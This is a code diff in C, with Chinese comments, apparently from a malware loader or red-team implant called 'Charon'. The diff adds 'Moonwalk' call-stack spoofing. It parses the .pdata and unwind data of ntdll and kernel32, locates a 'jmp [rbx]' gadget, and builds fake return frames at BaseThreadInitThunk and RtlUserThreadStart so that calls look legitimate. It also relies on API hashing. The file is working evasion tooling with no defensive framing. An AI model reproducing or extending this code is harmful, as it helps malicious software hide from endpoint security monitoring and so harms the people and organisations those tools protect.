@@ -6,25 +6,388 @@
 #include "generated/ApiHashes.h"
 #endif
 
-static GadgetInfo g_JmpRbxGadget = { 2, 0x23ff }; /* jmp qword ptr [rbx] */
-PVOID gad = NULL; /* 由 StackSpoof.S 通过 .extern 引用 */
+#define CHARON_MAX_UNWIND_CHAIN 16
+
+SPOOF_CONFIG g_SpoofConfig = { 0 }; /* 由 StackSpoof.S 通过 .extern 引用 */
+
+/** @brief 获取模块的 .text 节边界信息（遵循 CHARON_USE_HASH_SECTION 编译开关） */
+static BOOL GetModuleTextSection(HMODULE mod, SectionInfo* outText) {
+    if (!mod || !outText) {
+        return FALSE;
+    }
+#if CHARON_USE_HASH_SECTION
+    return GetSectionAddrByHash(mod, CHARON_HASH_SEC_TEXT, outText) ? TRUE : FALSE;
+#else
+    return GetSectionAddrByName(mod, ".text", outText) ? TRUE : FALSE;
+#endif
+}
+
+/** @brief 提取模块 PE 异常目录（.pdata RUNTIME_FUNCTION 数组） */
+static BOOL GetModulePdata(HMODULE mod, PRUNTIME_FUNCTION* outTable, DWORD* outCount) {
+    if (!mod || !outTable || !outCount) {
+        return FALSE;
+    }
+
+    PBYTE base = (PBYTE)mod;
+    if (*(PWORD)base != 0x5A4D) {
+        return FALSE;
+    }
+
+    PBYTE ntHeader = base + *(PDWORD)(base + 0x3C);
+    if (*(PDWORD)ntHeader != 0x00004550) {
+        return FALSE;
+    }
+
+    /* PE32+ Magic == 0x020B；Exception Directory 位于 OptionalHeader + 0x70 + 3 * 8 */
+    if (*(PWORD)(ntHeader + 0x18) != 0x020B) {
+        return FALSE;
+    }
+
+    DWORD dirRva  = *(PDWORD)(ntHeader + 0x18 + 0x70 + IMAGE_DIRECTORY_ENTRY_EXCEPTION * 8);
+    DWORD dirSize = *(PDWORD)(ntHeader + 0x18 + 0x70 + IMAGE_DIRECTORY_ENTRY_EXCEPTION * 8 + 4);
+    if (dirRva == 0 || dirSize < sizeof(RUNTIME_FUNCTION)) {
+        return FALSE;
+    }
+
+    *outTable = (PRUNTIME_FUNCTION)(base + dirRva);
+    *outCount = dirSize / (DWORD)sizeof(RUNTIME_FUNCTION);
+    return TRUE;
+}
+
+/** @brief 二分查找覆盖指定 RVA 的 RUNTIME_FUNCTION 条目 */
+static PRUNTIME_FUNCTION LookupRuntimeFunction(PRUNTIME_FUNCTION table, DWORD count, DWORD rva) {
+    if (!table || count == 0) {
+        return NULL;
+    }
+
+    DWORD low = 0;
+    DWORD high = count;
+    while (low < high) {
+        DWORD mid = low + (high - low) / 2;
+        PRUNTIME_FUNCTION rf = &table[mid];
+        if (rva < rf->BeginAddress) {
+            high = mid;
+        } else if (rva >= rf->EndAddress) {
+            low = mid + 1;
+        } else {
+            return rf;
+        }
+    }
+
+    return NULL;
+}
 
 /**
- * @brief 在 ntdll .text 节中搜索并缓存 jmp qword ptr [rbx] gadget 地址
+ * @brief 解析 UNWIND_INFO（含 CHAININFO）计算函数的静态栈帧大小
+ *
+ * @details 拒绝使用 FrameRegister（UWOP_SET_FPREG）或 UWOP_PUSH_MACHFRAME 的函数，
+ *          并要求最终栈帧大小满足 Win64 非叶函数对齐（(size & 0xF) == 8）。
+ */
+static BOOL CalcUnwindFrameSize(
+    PBYTE             modBase,
+    PRUNTIME_FUNCTION rf,
+    DWORD*            outFrameSize,
+    BYTE*             outPrologSize) {
+    if (!modBase || !rf || !outFrameSize) {
+        return FALSE;
+    }
+    if (rf->BeginAddress >= rf->EndAddress || rf->UnwindData == 0) {
+        return FALSE;
+    }
+
+    DWORD             totalSize = 0;
+    BYTE              firstProlog = 0;
+    PRUNTIME_FUNCTION cur = rf;
+
+    for (DWORD depth = 0; depth < CHARON_MAX_UNWIND_CHAIN; depth++) {
+        PUNWIND_INFO info = (PUNWIND_INFO)(modBase + (cur->UnwindData & ~1UL));
+        if (depth == 0) {
+            firstProlog = info->SizeOfProlog;
+        }
+        if (info->FrameRegister != 0) {
+            return FALSE;
+        }
+
+        BYTE i = 0;
+        while (i < info->CountOfCodes) {
+            UNWIND_CODE code = info->UnwindCode[i];
+            switch (code.UnwindOp) {
+            case UWOP_PUSH_NONVOL:
+                totalSize += 8;
+                i += 1;
+                break;
+
+            case UWOP_ALLOC_SMALL:
+                totalSize += ((DWORD)code.OpInfo * 8) + 8;
+                i += 1;
+                break;
+
+            case UWOP_ALLOC_LARGE:
+                if (code.OpInfo == 0) {
+                    if (i + 1 >= info->CountOfCodes) {
+                        return FALSE;
+                    }
+                    totalSize += (DWORD)info->UnwindCode[i + 1].FrameOffset * 8;
+                    i += 2;
+                } else {
+                    if (i + 2 >= info->CountOfCodes) {
+                        return FALSE;
+                    }
+                    DWORD lowPart  = (DWORD)info->UnwindCode[i + 1].FrameOffset;
+                    DWORD highPart = (DWORD)info->UnwindCode[i + 2].FrameOffset;
+                    totalSize += (highPart << 16) | lowPart;
+                    i += 3;
+                }
+                break;
+
+            case UWOP_SAVE_NONVOL:
+            case UWOP_SAVE_XMM128:
+                i += 2;
+                break;
+
+            case UWOP_SAVE_NONVOL_FAR:
+            case UWOP_SAVE_XMM128_FAR:
+            case UWOP_SPARE_CODE:
+                i += 3;
+                break;
+
+            case UWOP_EPILOG:
+                i += 1;
+                break;
+
+            case UWOP_SET_FPREG:
+            case UWOP_PUSH_MACHFRAME:
+            default:
+                return FALSE;
+            }
+        }
+
+        if (!(info->Flags & UNW_FLAG_CHAININFO)) {
+            break;
+        }
+
+        DWORD alignedCodes = ((DWORD)info->CountOfCodes + 1U) & ~1U;
+        cur = (PRUNTIME_FUNCTION)&info->UnwindCode[alignedCodes];
+        if (depth + 1 == CHARON_MAX_UNWIND_CHAIN) {
+            return FALSE;
+        }
+    }
+
+    if (totalSize == 0 || (totalSize & 0xF) != 8) {
+        return FALSE;
+    }
+
+    *outFrameSize = totalSize;
+    if (outPrologSize) {
+        *outPrologSize = firstProlog;
+    }
+    return TRUE;
+}
+
+/** @brief 在函数 prologue 之后扫描合法 call 指令，返回紧随 call 后的返回地址 */
+static BOOL FindCallAfterInFunc(
+    PBYTE             modBase,
+    PBYTE             textStart,
+    PBYTE             textEnd,
+    PRUNTIME_FUNCTION rf,
+    BYTE              prologSize,
+    PVOID*            outRetAddr) {
+    if (!modBase || !textStart || !textEnd || !rf || !outRetAddr) {
+        return FALSE;
+    }
+
+    PBYTE funcStart = modBase + rf->BeginAddress;
+    PBYTE funcEnd   = modBase + rf->EndAddress;
+    PBYTE scanStart = funcStart + prologSize;
+
+    if (scanStart < textStart) {
+        scanStart = textStart;
+    }
+    if (funcEnd > textEnd) {
+        funcEnd = textEnd;
+    }
+    if (scanStart >= funcEnd) {
+        return FALSE;
+    }
+
+    for (PBYTE p = scanStart; p + 6 <= funcEnd; p++) {
+        /* 匹配 call qword ptr [rip + disp32] (FF 15 xx xx xx xx) */
+        if (p[0] == 0xFF && p[1] == 0x15) {
+            int32_t disp = *(int32_t*)(p + 2);
+            PBYTE iatSlot = (p + 6) + disp;
+            if (iatSlot >= modBase && iatSlot + sizeof(PVOID) <= textEnd + 0x200000) {
+                *outRetAddr = (PVOID)(p + 6);
+                return TRUE;
+            }
+        }
+        /* 匹配 call rel32 (E8 xx xx xx xx)，校验目标落在当前 .text 节内 */
+        if (p[0] == 0xE8) {
+            int32_t rel = *(int32_t*)(p + 1);
+            PBYTE target = (p + 5) + rel;
+            if (target >= textStart && target < textEnd) {
+                *outRetAddr = (PVOID)(p + 5);
+                return TRUE;
+            }
+        }
+    }
+
+    return FALSE;
+}
+
+/** @brief 在 ntdll 中搜索满足最小栈帧容量（>= 0x38）的 jmp qword ptr [rbx] gadget */
+static BOOL FindJmpRbxFrame(HMODULE ntdllMod, PVOID* outGad, DWORD* outSize) {
+    SectionInfo       ntText = { 0 };
+    PRUNTIME_FUNCTION table = NULL;
+    DWORD             count = 0;
+
+    if (!GetModuleTextSection(ntdllMod, &ntText) || !GetModulePdata(ntdllMod, &table, &count)) {
+        return FALSE;
+    }
+
+    PBYTE modBase   = (PBYTE)ntdllMod;
+    PBYTE textStart = ntText.addr;
+    PBYTE textEnd   = ntText.addr + ntText.size;
+
+    for (DWORD i = 0; i < count; i++) {
+        PRUNTIME_FUNCTION rf = &table[i];
+        DWORD             frameSize = 0;
+        BYTE              prologSize = 0;
+        if (!CalcUnwindFrameSize(modBase, rf, &frameSize, &prologSize)) {
+            continue;
+        }
+        /* 需要至少 0x38 字节容纳 32B Shadow Space + 第 5/6 参数栈槽 */
+        if (frameSize < 0x38) {
+            continue;
+        }
+
+        PBYTE scanStart = modBase + rf->BeginAddress + prologSize;
+        PBYTE scanEnd   = modBase + rf->EndAddress;
+        if (scanStart < textStart) {
+            scanStart = textStart;
+        }
+        if (scanEnd > textEnd) {
+            scanEnd = textEnd;
+        }
+
+        for (PBYTE p = scanStart; p + 2 <= scanEnd; p++) {
+            if (p[0] == 0xFF && p[1] == 0x23) {
+                *outGad = (PVOID)p;
+                *outSize = frameSize;
+                return TRUE;
+            }
+        }
+    }
+
+    return FALSE;
+}
+
+/** @brief 在指定系统模块中搜索一个带合法 call 返回地址的干净中间栈帧 */
+static BOOL FindCleanCallFrame(
+    HMODULE mod,
+    PVOID   excludeRet,
+    PVOID*  outRet,
+    DWORD*  outSize) {
+    SectionInfo       text = { 0 };
+    PRUNTIME_FUNCTION table = NULL;
+    DWORD             count = 0;
+
+    if (!GetModuleTextSection(mod, &text) || !GetModulePdata(mod, &table, &count)) {
+        return FALSE;
+    }
+
+    PBYTE modBase   = (PBYTE)mod;
+    PBYTE textStart = text.addr;
+    PBYTE textEnd   = text.addr + text.size;
+
+    for (DWORD i = 0; i < count; i++) {
+        PRUNTIME_FUNCTION rf = &table[i];
+        DWORD             frameSize = 0;
+        BYTE              prologSize = 0;
+        if (!CalcUnwindFrameSize(modBase, rf, &frameSize, &prologSize) || frameSize < 0x28) {
+            continue;
+        }
+
+        PVOID retAddr = NULL;
+        if (FindCallAfterInFunc(modBase, textStart, textEnd, rf, prologSize, &retAddr)) {
+            if (retAddr != excludeRet) {
+                *outRet = retAddr;
+                *outSize = frameSize;
+                return TRUE;
+            }
+        }
+    }
+
+    return FALSE;
+}
+
+/** @brief 解析锚点函数（BaseThreadInitThunk / RtlUserThreadStart）的栈帧大小与 call 返回点 */
+static BOOL ResolveAnchorFrame(HMODULE mod, PVOID funcAddr, PVOID* outRet, DWORD* outSize) {
+    if (!mod || !funcAddr || !outRet || !outSize) {
+        return FALSE;
+    }
+
+    SectionInfo       text = { 0 };
+    PRUNTIME_FUNCTION table = NULL;
+    DWORD             count = 0;
+    if (!GetModuleTextSection(mod, &text) || !GetModulePdata(mod, &table, &count)) {
+        return FALSE;
+    }
+
+    PBYTE modBase = (PBYTE)mod;
+    DWORD rva = (DWORD)((PBYTE)funcAddr - modBase);
+    PRUNTIME_FUNCTION rf = LookupRuntimeFunction(table, count, rva);
+    if (!rf) {
+        return FALSE;
+    }
+
+    DWORD frameSize = 0;
+    BYTE  prologSize = 0;
+    if (!CalcUnwindFrameSize(modBase, rf, &frameSize, &prologSize)) {
+        return FALSE;
+    }
+
+    return FindCallAfterInFunc(modBase, text.addr, text.addr + text.size, rf, prologSize, outRet)
+        ? (*outSize = frameSize, TRUE)
+        : FALSE;
+}
+
+/**
+ * @brief 初始化 Moonwalk 合成栈帧配置（解析系统模块 .pdata / UNWIND_INFO）
+ *
+ * @return BOOL  全部合成帧与 Gadget 解析成功返回 TRUE，否则返回 FALSE
+ */
+BOOL InitSpoofConfig(VOID) {
+    if (g_SpoofConfig.GadJmpRbx != NULL) {
+        return TRUE;
+    }
+
+    SPOOF_CONFIG cfg = { 0 };
+
+    if (!FindJmpRbxFrame(pNtdll, &cfg.GadJmpRbx, &cfg.GadFrameSize)) {
+        return FALSE;
+    }
+    if (!ResolveAnchorFrame(pKernel32, (PVOID)API.BaseThreadInitThunk, &cfg.BaseThreadRet, &cfg.BaseThreadSize)) {
+        return FALSE;
+    }
+    if (!ResolveAnchorFrame(pNtdll, (PVOID)API.RtlUserThreadStart, &cfg.RtlThreadRet, &cfg.RtlThreadSize)) {
+        return FALSE;
+    }
+    if (!FindCleanCallFrame(pKernel32, cfg.BaseThreadRet, &cfg.Frame1RetAddr, &cfg.Frame1Size)) {
+        return FALSE;
+    }
+
+    g_SpoofConfig = cfg;
+    return TRUE;
+}
+
+/**
+ * @brief 初始化并返回 ntdll .text 节中的 jmp qword ptr [rbx] gadget 地址
  *
  * @return PVOID  成功返回 gadget 地址，失败返回 NULL
  */
 PVOID InitSpoofGadget(VOID) {
-    if (gad == NULL) {
-        SectionInfo NtText = { 0 };
-#if CHARON_USE_HASH_SECTION
-        if (GetSectionAddrByHash(pNtdll, CHARON_HASH_SEC_TEXT, &NtText)) {
-#else
-        if (GetSectionAddrByName(pNtdll, ".text", &NtText)) {
-#endif
-            gad = FindGadget(&NtText, &g_JmpRbxGadget);
-        }
+    if (!InitSpoofConfig()) {
+        return NULL;
     }
-
-    return gad;
+    return g_SpoofConfig.GadJmpRbx;
 }
